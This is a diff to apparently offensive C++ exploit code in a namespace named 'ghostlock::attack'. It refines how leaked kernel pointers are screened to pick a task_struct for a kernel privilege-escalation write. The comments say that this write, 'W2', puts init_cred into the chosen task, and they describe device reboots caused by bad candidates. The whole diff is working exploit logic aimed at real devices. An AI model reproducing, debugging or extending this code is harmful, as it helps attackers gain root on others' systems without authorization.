@@ -487,7 +487,21 @@ namespace ghostlock::attack {
                         uint64_t v = regs[i];
                         /* the tag nibble replaces bits 56-59; 0xf restores the canonical VA */
                         v |= 0x0fULL << 56;
-                        if (in_direct_map(v))
+                        /* STRICT direct-map only: this is a runtime-leaked
+                         * task_struct pointer, never an image address. The
+                         * GL_KERNEL_VBASE-widened in_direct_map lets image
+                         * pointers win the vote (VM/device: child_task came
+                         * back as 0xffffffc0... and W2 wrote into the image
+                         * mapping -> reboot). */
+                        if (v > ghostlock::kernel::DIRECT_MAP_BASE &&
+                            v < ghostlock::kernel::g_direct_map_end &&
+                            /* THREAD_SIZE-aligned candidates are thread-stack
+                             * bases (task->stack lives in every hot frame);
+                             * voting one in as "the task" made W2 write
+                             * init_cred into a live kernel stack (device:
+                             * instant reboot; leaked 0x...938000 vs a real
+                             * task's 0x...40ca00-style alignment). */
+                            (v & 0x3fffULL) != 0)
                             cands[static_cast<size_t>(nc++)] = v;
                     }
                 }
